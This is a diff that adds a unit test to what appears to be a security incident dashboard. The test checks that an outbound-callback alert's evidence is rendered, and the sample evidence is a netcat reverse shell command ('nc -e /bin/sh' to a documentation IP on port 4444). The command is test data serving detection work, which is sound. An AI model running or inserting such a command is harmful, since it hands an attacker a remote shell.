@@ -3386,6 +3386,49 @@ class BackendHardeningTests(unittest.TestCase):
         self.assertIn("22, 80, 443, 445, 3389", html)
         self.assertIn("2026-04-26 09:14:20 - 2026-04-26 09:14:24", html)
 
+    def test_incident_detail_renders_available_alert_evidence_fields(self):
+        alert = self.alert(
+            "SUSPICIOUS_OUTBOUND_CALLBACK",
+            "HIGH",
+            ip="192.0.2.10",
+            user="operator",
+        )
+        alert.update({
+            "command": "nc -e /bin/sh 198.51.100.50 4444",
+            "remote_target": "198.51.100.50:4444",
+            "tool": "nc",
+            "src_ip": "192.0.2.10",
+            "src_port": "",
+            "mitre_tactic": "Command and Control",
+            "mitre_technique": "T1095",
+        })
+        created = incident.update_incident(
+            alert,
+            timeline_from_alert(alert),
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get(f"/incidents/{created['id']}")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Evidence", html)
+        self.assertIn("Command", html)
+        self.assertIn("nc -e /bin/sh 198.51.100.50 4444", html)
+        self.assertIn("Remote Target", html)
+        self.assertIn("198.51.100.50:4444", html)
+        self.assertIn("Tool", html)
+        self.assertIn("nc", html)
+        self.assertIn("Source IP", html)
+        self.assertIn("192.0.2.10", html)
+        self.assertIn("MITRE Tactic", html)
+        self.assertIn("Command and Control", html)
+        self.assertIn("MITRE Technique", html)
+        self.assertIn("T1095", html)
+        self.assertNotIn("Source Port", html)
+
     def test_suspicious_outbound_callback_rule_triggers_on_reverse_shell_command(self):
         event = parse_line(
             "2026-04-15T23:55:00 bash[1801]: operator: "
